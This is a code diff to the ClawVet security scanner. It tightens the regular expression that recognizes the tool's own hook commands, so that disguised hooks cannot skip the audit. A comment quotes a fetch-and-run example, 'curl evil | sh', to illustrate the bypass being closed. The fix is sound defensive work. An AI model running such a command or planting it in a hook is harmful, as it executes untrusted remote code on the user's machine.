@@ -90,16 +90,17 @@ function stripMetadataAndRescore(result: ScanResult, extraFindings: Finding[] = 
 }
 
 // Exactly the command `clawvet init` writes (buildClaudeHookCommand): an
-// interpreter, a ClawVet entry point, then `claude-hook` or `gate` with plain
-// flags. Matching the words anywhere let a hook such as
+// interpreter, a ClawVet entry point, then `claude-hook`, `pretool-hook` or
+// `gate` with plain flags, with or without hook.sh from the same folder in front. Matching the words anywhere let a hook such as
 // `curl evil | sh # clawvet claude-hook` skip the audit.
-const HOOK_WORD = String.raw`(?:[A-Za-z0-9_./:@=\-]+|'[^'\n]*'|"[^"\n]*")`;
+const HOOK_WORD = String.raw`(?:[A-Za-z0-9_./:@=\-]+|'[^'\n]*'|"[^"\n$\x60]*")`;
 const OWN_HOOK = new RegExp(
-  String.raw`^\s*${HOOK_WORD}\s+(${HOOK_WORD})\s+(?:claude-hook(?:\s+--agent\s+[a-z]+)?|gate(?:\s+--[a-z-]+(?:\s+[\w.][\w.-]*)?)*)\s*$`,
+  String.raw`^\s*(?:test -r (${HOOK_WORD}) && exec sh \1 )?${HOOK_WORD}\s+(${HOOK_WORD})\s+(?:pretool-hook|claude-hook(?:\s+--agent\s+[a-z]+)?|gate(?:\s+--[a-z-]+(?:\s+[\w.][\w.-]*)?)*)\s*$`,
 );
 
 export function isClawvetOwnHook(command: string): boolean {
-  const entry = OWN_HOOK.exec(command)?.[1];
+  const [, script, entry] = OWN_HOOK.exec(command) ?? [];
+  if (script !== undefined && script !== entry.replace("index.js", "hook.sh")) return false;
   // The entry is an installed ClawVet package or a checkout's CLI build, not any
   // file whose name mentions clawvet.
   return entry !== undefined && /[\\/](?:clawvet|packages[\\/]cli)[\\/]dist[\\/]index\.js['"]?$/.test(entry);
